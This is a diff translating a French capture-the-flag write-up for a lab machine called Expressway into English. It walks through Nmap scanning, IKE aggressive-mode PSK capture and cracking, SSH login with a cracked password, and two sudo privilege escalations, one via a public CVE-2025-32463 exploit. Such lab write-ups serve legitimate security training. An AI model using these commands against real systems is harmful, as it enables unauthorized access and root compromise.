@@ -32,21 +32,21 @@ layout:
 * Exploiting CVE-2025-32462
 {% endhint %}
 
-#### **Création de l'espace de travail :**
+#### **Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (52).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### **Vérification de la Connectivité VPN**
+#### **VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (53).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### **Recherche des ports ouverts avec Nmap :**
+#### **Searching for open ports with Nmap:**
 
-La première étape consiste à identifier les services exposés. Nous effectuons un balayage rapide des ports TCP et UDP.
+The first step is to identify the exposed services. We perform a quick scan of TCP and UDP ports.
 
 #### Scan TCP
 
@@ -64,7 +64,7 @@ nmap -sU --top-ports 100 --open -vvv -n 10.129.238.52 -oG allPortsUDP
 
 #### Scan des versions et services
 
-Après avoir identifié les ports, nous approfondissons les recherches sur les services spécifiques :
+After identifying the ports, we dig deeper into specific services:
 
 * TCP : Port 22 (SSH)
 * UDP : Ports 68, 69 (TFTP), 500 (ISAKMP/VPN), 4500 (IPsec-NAT-T)
@@ -81,17 +81,17 @@ nmap -sUCV -p 68,69,500,4500 10.129.238.52 -oN targetedUDP
 
 ### Intrusion : Exploitation IKE (VPN)
 
-Le port 500 UDP indique un service d'échange de clés (IKE). Nous tentons de capturer le Pre-Shared Key (PSK) en utilisant le mode agressif.
+Port 500 UDP indicates a key exchange service (IKE). We are attempting to capture the Pre-Shared Key (PSK) using aggressive mode.
 
 #### Identification de l'ID
 
-Nous utilisons `ike-scan` pour vérifier si le mode agressif est activé :.
+We use `ike-scan` to check if aggressive mode is enabled:.
 
 ```bash
 sudo ike-scan -A 10.129.238.52
 ```
 
-* Résultat : Handshake réussi. ID détecté : `ike@expressway.htb`.
+* Result: Handshake successful. ID detected: `ike@expressway.htb`.
 
 #### Capture et cassage du Hash PSK
 
@@ -101,31 +101,31 @@ sudo ike-scan -A 10.129.238.52
 sudo ike-scan -A -id ike@expressway.htb --pskcrack=expressway.psk 10.129.238.52
 ```
 
-Nous extrayons le hash pour tenter une attaque par force brute avec le dictionnaire `rockyou.txt`.
+We extract the hash to attempt a brute force attack with the `rockyou.txt` dictionary.
 
 ```bash
 hashcat expressway.psk /usr/share/wordlists/rockyou.txt
 ```
 
-* Identifiants obtenus : `ike` : `freakingrockstarontheroad`
+* Credentials obtained: `ike`: `freakingrockstarontheroad`
 
 <figure><img src="../../../.gitbook/assets/image (57).png" alt=""><figcaption></figcaption></figure>
 
-#### Accès Initial
+#### Initial Access
 
-Connexion via SSH avec les identifiants trouvés :
+Connection via SSH with the credentials found:
 
 ```bash
 ssh ike@10.129.238.52
 ```
 
-## Escalade de privilèges
+## Privilege escalation
 
-Deux vecteurs ont été confirmés pour élever les privilèges au rang de root.
+Two vectors have been confirmed to elevate privileges to root.
 
-### Méthode 1 : CVE-2025-32463 (Vulnerability Sudo)
+### Method 1: CVE-2025-32463 (Vulnerability Sudo)
 
-En vérifiant la version de sudo avec `sudo -V`, nous constatons que la version est la 1.9.17, qui est vulnérable.
+Checking the sudo version with `sudo -V`, we see that the version is 1.9.17, which is vulnerable.
 
 {% embed url="https://github.com/MohamedKarrab/CVE-2025-32463" %}
 
@@ -138,7 +138,7 @@ git clone https://github.com/MohamedKarrab/CVE-2025-32463.git
 cd CVE-2025-32463
 ```
 
-Exécution des scripts de compilation et d'exploitation :
+Executing the compilation and exploitation scripts:
 
 ```bash
 ./mkall-dynamic.sh
@@ -147,9 +147,9 @@ Exécution des scripts de compilation et d'exploitation :
 
 <figure><img src="../../../.gitbook/assets/image (60).png" alt=""><figcaption></figcaption></figure>
 
-### Méthode 2 : Abus du groupe Proxy et Hostnames
+### Method 2: Abuse of Proxy and Hostnames group
 
-En auditant les groupes de l'utilisateur, nous voyons que nous appartenons au groupe proxy. Nous recherchons les fichiers associés :
+By auditing the user's groups, we see that we belong to the proxy group. We are looking for the associated files:
 
 <figure><img src="../../../.gitbook/assets/image (61).png" alt=""><figcaption></figcaption></figure>
 
@@ -161,7 +161,7 @@ find / -group proxy 2>/dev/null
 
 <figure><img src="../../../.gitbook/assets/image (62).png" alt=""><figcaption></figcaption></figure>
 
-Nous découvrons un sous-domaine interne : `offramp.expressway.htb`.
+We discover an internal subdomain: `offramp.expressway.htb`.
 
 ```bash
 cat /var/log/squid/access.log.1 | grep httpp
@@ -169,17 +169,17 @@ cat /var/log/squid/access.log.1 | grep httpp
 
 <figure><img src="../../../.gitbook/assets/image (63).png" alt=""><figcaption></figcaption></figure>
 
-En vérifiant les politiques sudo pour ce domaine spécifique, nous découvrons que nous avons des permissions totales :
+Checking the sudo policies for this specific domain we discover that we have full permissions:
 
 ```bash
 sudo -h offramp.expressway.htb -l
 ```
 
-Résultat : Nous pouvons exécuter n'importe quelle commande en tant que root dans ce contexte d'hôte.
+Result: We can run any command as root in this host context.
 
 <figure><img src="../../../.gitbook/assets/image (66).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution finale pour Root :**
+**Final execution for Root:**
 
 ```bash
 sudo -h offramp.expressway.htb /bin/bash
